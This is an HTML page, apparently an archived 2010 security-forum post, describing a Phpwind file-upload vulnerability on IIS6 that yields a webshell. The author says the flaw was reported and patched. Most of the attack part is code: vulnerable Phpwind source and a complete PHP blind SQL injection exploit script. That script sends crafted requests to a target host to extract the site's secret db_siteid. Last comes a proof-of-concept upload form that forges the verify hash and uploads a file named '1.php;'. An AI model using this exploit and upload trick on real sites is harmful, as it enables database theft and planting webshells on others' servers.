@@ -1,0 +1,353 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Phpwind 注入以及利用之二：文件上传拿shell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Phpwind 注入以及利用之二：文件上传拿shell</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-09-05 21:33:19
+
+<br>
+
+浏览：4192
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Phpwind 注入以及利用之二：文件上传拿shell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-09-05 21:33:19</span>
+<span class="meta_comments"><a href="articles-1359.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">4192</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><div class="quote"><blockquote>已经上报厂商了修复了，月底再发吧！<br>
+<br>
+另外非常迫切的期盼1楼的首发...<br>
+<br>
+------------------------------------------------------------------<br>
+<br>
+10月1日：因为月底出差昨天刚回，一直没时间写，今天国庆补上，另外再次鄙视下本文评论里的1楼...</blockquote></div><br>
+
+<br>
+上传漏洞现在很难会出现的，更别说强大的pw了，所以很多朋友是不是认为我这个标题唬人了？不过还确实是上传漏洞，不过呢，这个漏洞的利用需要两个条件，所以说其实很鸡肋，但之前还是蛮好用的，只要满足条件，屡试不爽的。好了，先说条件：<br>
+1.必须存在注入，可以注入出$db_siteid，因为前面那里发布的注入（以及其他某些地方的注入），可以轻松得到；<br>
+2.必须是IIS6，这个是致命的鸡肋点，漏洞利用的是IIS6的文件解析漏洞（其实不用想也知道，无论dz、pw或者其他cms不会有允许上传php之类后缀文件的）。<br>
+<br>
+由于官方已经在我上报不久一起补丁了，所以我相信应该有人已经通过分析补丁知道漏洞在哪儿了，好了，先看代码（文件是job.php，也很可能在其他可上传的文件中）：<div id="code0"><pre><code class="php">...<br>
+<br>
+} elseif ($action == 'uploadicon') {<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (empty($_GET['step'])) {<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; list($db_upload,$db_imglen,$db_imgwidth,$db_imgsize) = explode("\t",$db_upload);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; InitGP(array('uid','verify'));//可以控制的两个参数<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $swfhash = GetVerify($uid);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; checkVerify('swfhash');//这里很有趣<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; require_once(R_P . 'lib/upload/faceupload.class.php');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $face = new FaceUpload($uid);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; PwUpload::upload($face);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $uploaddb = $face-&gt;getAttachs();<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; echo $db_bbsurl.'/'.$attachpath.'/'.$uploaddb['fileuploadurl'].'?'.$timestamp;exit;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+<br>
+...</code></pre></div>先来看看代码中我标注的有趣的地方，看能否绕过checkVerify('swfhash')。找找checkVerify函数：<div id="code1"><pre><code class="php">function checkVerify($hash = 'verifyhash') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; GetGP('verify') &lt;&gt; $GLOBALS[$hash] &amp;&amp; Showmsg('illegal_request');//看参数是啥了<br>
+}</code></pre></div>于是checkVerify('swfhash')其实就是检查$swfhash了，而$swfhash是通过GetVerify函数获得的，于是看看GetVerify函数：<div id="code2"><pre><code class="php">function GetVerify($str,$app = null) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; empty($app) &amp;&amp; $app = $GLOBALS['db_siteid'];//关键就是db_siteid了，而db_siteid可以通过注入获得<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return substr(md5($str.$app.$GLOBALS['pwServer']['HTTP_USER_AGENT']),8,8);<br>
+}</code></pre></div>于是好办了，先通过注入获得db_siteid，然后获取自己的'HTTP_USER_AGENT'（直接构造也行），可以轻松绕过前面的限制，接着就直接看上传类了，$uid可以控制就可以自定义上传文件名了：<div id="code3"><pre><code class="php">&lt;?php<br>
+!defined('P_W') &amp;&amp; exit('Forbidden');<br>
+<br>
+require_once(R_P . 'lib/upload.class.php');<br>
+<br>
+class FaceUpload extends uploadBehavior {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; var $db;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; var $uid;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; var $attachs;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function FaceUpload($uid) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $db,$db_imgsize;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; parent::uploadBehavior();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;uid = $uid;//这里没有int就悲剧了...<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;db =&amp; $db;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;ifftp = 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; !$db_imgsize &amp;&amp; $db_imgsize = 1000;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;ftype = array(<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'gif'&nbsp;&nbsp;=&gt; $db_imgsize,&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'jpg'&nbsp;&nbsp;=&gt; $db_imgsize,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'jpeg' =&gt; $db_imgsize,&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'bmp'&nbsp;&nbsp;=&gt; $db_imgsize,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 'png'&nbsp;&nbsp;=&gt; $db_imgsize<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function allowType($key) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return true;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function getFilePath($currUpload) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $filename = $this-&gt;uid . '_tmp.' . $currUpload['ext'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $savedir = 'upload/' . str_pad(substr($this-&gt;uid,-2),2,'0',STR_PAD_LEFT) . '/';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return array($filename, $savedir, '', '');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function update($uploaddb) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $this-&gt;attachs = $uploaddb;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; function getAttachs() {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return current($this-&gt;attachs);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+?&gt;</code></pre></div>晚上写文章的时候，发现貌似phpwind今年3月份发布了针对这个漏洞的一个补丁的...但由于phpwind版本比较混乱，所以有的版本存在，有的版本不存在，然后9月6日的新版本已经都补丁上了~<br>
+<br>
+好了，最后想说的是：其实有的时候，注入可以远远超过其本身的应用，哪怕有的时候不能update，哪怕有的时候密码破解不出来...（也许涉及后话）...<br>
+<br>
+附一，上次那个注入漏洞获取db_siteid：<div id="code4"><pre><code class="php">&lt;?<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+PHPWind v7.5&nbsp;&nbsp;"ajax" SQL injection/db_siteid credentials disclosure exploit<br>
+BY oldjun([url]www.oldjun.com[/url])<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+<br>
+if ($argc&lt;3) {<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+Usage: php '.$argv[0].' host path<br>
+host: target server (ip/hostname),without"http://"<br>
+path: path to phpwind<br>
+Example:<br>
+php '.$argv[0].' localhost / <br>
+--------------------------------------------------------------------------------<br>
+');<br>
+die;<br>
+}<br>
+<br>
+function getrand($i)<br>
+{<br>
+ for($j=0;$j&lt;=$i-1;$j++)<br>
+ {<br>
+&nbsp;&nbsp;srand((double)microtime()*1000000);<br>
+&nbsp;&nbsp;$randname=rand(!$j ? 1: 0,9);<br>
+&nbsp;&nbsp;$randnum.=$randname;<br>
+ }<br>
+ return $randnum;<br>
+}<br>
+<br>
+function sendpacketii($packet)<br>
+{<br>
+global&nbsp;&nbsp;$host, $html;<br>
+$ock=fsockopen(gethostbyname($host),'80');<br>
+if (!$ock) {<br>
+echo 'No response from '.$host; die;<br>
+}<br>
+fputs($ock,$packet);<br>
+$html='';<br>
+while (!feof($ock)) {<br>
+$html.=fgets($ock);<br>
+}<br>
+fclose($ock);<br>
+}<br>
+<br>
+$host=$argv[1];<br>
+$path=$argv[2];<br>
+$prefix="pw_";<br>
+<br>
+//modify cookie and agent<br>
+$cookie="e7edf_c_stamp=1284046856; cnzz_a2173231=5; sin2173231=none; rtime=0; ltime=1284047146468; cnzz_eid=78886253-1284032004-; e7edf_lastpos=other; e7edf_cknum=AAsNUQgKAQcABms%2FUVoCAFVWVwsCVggIUgNRU1BQDloCA1IDAwkEVwpcBQc%3D; e7edf_ol_offset=291; e7edf_ipstate=1284032143; e7edf_winduser=AAgGVTFYBQEGBlsPAVpUBAMDCVxQBg5dUFRWVAADBQFTBwUHAjA%3D; e7edf_ck_info=%2F%09; cnzz_user=oldjun; e7edf_lastvisit=22%091284046856%09%2Fpw_ajax.php%3Faction%3Djobpop%26nowtime%3D1284047153125%26verify%3D7abd84b0; e7edf_jobpop=1";<br>
+$useragent="Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 5.1; Trident/4.0; Fuck GFW; Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1) ; .NET CLR 2.0.50727; .NET CLR 3.0.4506.2152; .NET CLR 3.5.30729)";<br>
+<br>
+if (($path[0]&lt;&gt;'/') or ($path[strlen($path)-1]&lt;&gt;'/'))<br>
+{echo 'Error... check the path!'; die;}<br>
+<br>
+/*get&nbsp; &nbsp;$prefix*/<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;pctype=topic&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+if (eregi("in your SQL syntax",$html))<br>
+{<br>
+$temp=explode("FROM ",$html);<br>
+if(isset($temp[1])){$temp2=explode("topicvalue1",$temp[1]);}<br>
+if($temp2[0])<br>
+$prefix=$temp2[0];<br>
+echo "[+]prefix -&gt; ".$prefix."\n";<br>
+echo "[~]exploting now,plz waiting\r\n";<br>
+}else{<br>
+die("Wrong path or not Login!!!\r\n".$html);<br>
+}<br>
+<br>
+/*get db_siteid*/<br>
+$chars[0]=0;//null<br>
+$chars=array_merge($chars,range(30,39)); //hex-numbers<br>
+$chars=array_merge($chars,range(61,66));//hex- a-f letters<br>
+$db_siteid="";$str="";$sql="";<br>
+while (strlen($db_siteid)&lt;32)<br>
+{<br>
+for ($i=30; $i&lt;=66; $i++)<br>
+{<br>
+if (in_array($i,$chars))<br>
+{<br>
+$sql="0x".$str.$i."25";<br>
+$packet ="GET ".$path."pw_ajax.php?action=pcdelimg&amp;fieldname=db_name/**/from/**/".$prefix."config/**/where/**/db_name/**/like/**/0x64625F736974656964/**/and/**/db_value/**/like/**/".$sql."/**/union/**/select/**/0x312E2E31%23&amp;id=1 HTTP/1.0\r\n";<br>
+$packet.="Host: ".$host."\r\n";<br>
+$packet.="User-Agent: ".$useragent."\r\n";<br>
+$packet.="Cookie: ".$cookie."\r\n";<br>
+$packet.="Connection: Close\r\n\r\n";<br>
+sendpacketii($packet);<br>
+//die($html);<br>
+if (!eregi("fail",$html))<br>
+{<br>
+$str=$str.$i;<br>
+$db_siteid.=hex2asc($i);<br>
+echo"[+]pwd:".$db_siteid."\r\n";break;}<br>
+}<br>
+if ($i==66) {die("Exploit failed...");}<br>
+}<br>
+}<br>
+print_r('<br>
+--------------------------------------------------------------------------------<br>
+[+]db_siteid -&gt; '.$db_siteid.'<br>
+--------------------------------------------------------------------------------<br>
+');<br>
+function is_hash($hash)<br>
+{<br>
+if (ereg("^[a-f0-9]{32}",trim($hash))) {return true;}<br>
+else {return false;}<br>
+}<br>
+if (is_hash($db_siteid)) {echo "Exploit succeeded...";}<br>
+else {echo "Exploit failed...";}<br>
+<br>
+function hex2asc($str) {<br>
+&nbsp; &nbsp; $str = join('',explode('\x',$str));<br>
+&nbsp; &nbsp; $len = strlen($str);<br>
+&nbsp; &nbsp; for ($i=0;$i&lt;$len;$i+=2) $data.=chr(hexdec(substr($str,$i,2)));<br>
+&nbsp; &nbsp; return $data;<br>
+}<br>
+function asc2hex($str){<br>
+&nbsp; &nbsp; $hex=base_convert($str,10,16);<br>
+&nbsp; &nbsp; return strlen($hex)==2?$hex:"0".$hex;<br>
+}<br>
+?&gt;</code></pre></div>附二：利用poc<br>
+<br>
+先利用上面的注入exp获取$db_siteid，再运行：<div id="code5"><pre><code class="php">$verify=substr(md5($uid.$db_siteid.$GLOBALS['pwServer']['HTTP_USER_AGENT']),8,8)获取$verify</code></pre></div>替换下面的$verify：<div id="code6"><pre><code class="vb">&lt;form method="post" action="http://127.0.0.1/pw/job.php?action=uploadicon&amp;verify=537f0b79&amp;uid=1.php;" enctype="multipart/form-data"&gt;<br>
+file:&lt;input type="file" name="file1" size="80" /&gt;<br>
+&lt;input type="submit" value="gogogo"/&gt;&lt;/td&gt;<br>
+&lt;/form&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
